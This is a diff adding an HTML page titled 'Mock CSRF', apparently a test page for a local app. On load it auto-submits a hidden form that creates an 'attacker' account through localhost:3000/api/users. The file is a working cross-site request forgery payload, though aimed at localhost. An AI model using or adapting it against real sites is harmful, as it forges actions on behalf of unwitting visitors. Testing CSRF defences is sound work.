@@ -1,0 +1,8 @@
+<!doctype html><meta charset="utf-8"><title>Mock CSRF</title>
+<h1>Mock CSRF</h1>
+<form id="f" method="POST" action="http://localhost:3000/api/users">
+  <input type="hidden" name="name" value="CSRF Attacker">
+  <input type="hidden" name="email" value="attacker@example.com">
+  <input type="hidden" name="password" value="123456">
+</form>
+<script>document.getElementById('f').submit();</script>
